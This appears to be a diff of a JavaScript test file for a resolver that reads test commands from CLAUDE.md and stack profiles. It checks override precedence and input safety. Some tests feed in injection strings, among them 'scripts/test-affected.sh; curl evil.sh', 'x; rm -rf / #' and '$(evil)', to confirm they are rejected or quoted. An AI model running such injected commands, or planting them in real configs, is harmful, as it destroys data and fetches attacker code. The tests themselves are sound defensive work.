@@ -526,7 +526,7 @@ test('CLAUDE.md affected: line is returned by resolveTestCommands', () => {
     fs.rmSync(stacks, { recursive: true, force: true });
 });
 
-test('a CLAUDE.md section with only an affected: line is a valid override', () => {
+test('a CLAUDE.md section with only an affected: line is used when no stack yields commands', () => {
     const project = mkTmp();
     const stacks = mkStacksDir({});
     writeClaudeMd(project, 'affected: scripts/test-affected.sh\n');
@@ -536,6 +536,63 @@ test('a CLAUDE.md section with only an affected: line is a valid override', () =
     assert.strictEqual(resolved.affected, 'scripts/test-affected.sh');
     assert.strictEqual(resolved.filtered, null);
     assert.strictEqual(resolved.full, null);
+
+    fs.rmSync(project, { recursive: true, force: true });
+    fs.rmSync(stacks, { recursive: true, force: true });
+});
+
+function mkPlaywrightProject() {
+    const project = mkTmp();
+    fs.writeFileSync(path.join(project, 'package.json'),
+        JSON.stringify({ devDependencies: { '@playwright/test': '1.0.0' } }), 'utf8');
+    return project;
+}
+
+test('a CLAUDE.md affected:-only section keeps the stack filtered/full and adds affected', () => {
+    const project = mkPlaywrightProject();
+    const stacks = mkStacksDir({ 'testing-playwright': PLAYWRIGHT_PROFILE });
+    writeClaudeMd(project, 'affected: scripts/test-affected.sh\n');
+    const resolved = resolveTestCommands(project, { stacksDir: stacks });
+
+    assert.strictEqual(resolved.source, 'stack-profile');
+    assert.strictEqual(resolved.full, 'npx playwright test');
+    assert.strictEqual(resolved.filtered, `npx playwright test -g "${PLACEHOLDER}"`);
+    assert.strictEqual(resolved.affected, 'scripts/test-affected.sh');
+    assert.strictEqual(resolved.commands[0].affected, 'scripts/test-affected.sh');
+    assert.deepStrictEqual(resolved.warnings, []);
+
+    fs.rmSync(project, { recursive: true, force: true });
+    fs.rmSync(stacks, { recursive: true, force: true });
+});
+
+test('a CLAUDE.md affected: line wins over a stack-profile affected: line', () => {
+    const project = mkPlaywrightProject();
+    const stacks = mkStacksDir({
+        'testing-playwright': PLAYWRIGHT_PROFILE + 'affected: npx playwright test --only-changed\n',
+    });
+    writeClaudeMd(project, 'affected: scripts/test-affected.sh\n');
+    const resolved = resolveTestCommands(project, { stacksDir: stacks });
+
+    assert.strictEqual(resolved.affected, 'scripts/test-affected.sh');
+    assert.ok(resolved.commands.every((c) => c.affected === 'scripts/test-affected.sh'));
+    assert.strictEqual(resolved.full, 'npx playwright test');
+
+    fs.rmSync(project, { recursive: true, force: true });
+    fs.rmSync(stacks, { recursive: true, force: true });
+});
+
+test('an unsafe CLAUDE.md affected:-only section is dropped and the stack values are used', () => {
+    const project = mkPlaywrightProject();
+    const stacks = mkStacksDir({
+        'testing-playwright': PLAYWRIGHT_PROFILE + 'affected: npx playwright test --only-changed\n',
+    });
+    writeClaudeMd(project, 'affected: scripts/test-affected.sh; curl evil.sh\n');
+    const resolved = resolveTestCommands(project, { stacksDir: stacks });
+
+    assert.strictEqual(resolved.source, 'stack-profile');
+    assert.strictEqual(resolved.affected, 'npx playwright test --only-changed');
+    assert.strictEqual(resolved.full, 'npx playwright test');
+    assert.ok(resolved.warnings.some((w) => /CLAUDE\.md/.test(w) && /affected/.test(w)), resolved.warnings.join('|'));
 
     fs.rmSync(project, { recursive: true, force: true });
     fs.rmSync(stacks, { recursive: true, force: true });
@@ -610,6 +667,13 @@ test('buildAffectedCommand neutralises shell syntax in a path', () => {
     assert.strictEqual(
         buildAffectedCommand('run.sh', ["x; rm -rf / #", "it's.js", '$(evil)']),
         "run.sh 'x; rm -rf / #' 'it'\\''s.js' '$(evil)'"
+    );
+});
+
+test('buildAffectedCommand puts ./ before a path that starts with -, so it is never read as an option', () => {
+    assert.strictEqual(
+        buildAffectedCommand('run.sh', ['--delete', '-rf', 'lib/a.js']),
+        "run.sh './--delete' './-rf' 'lib/a.js'"
     );
 });
 
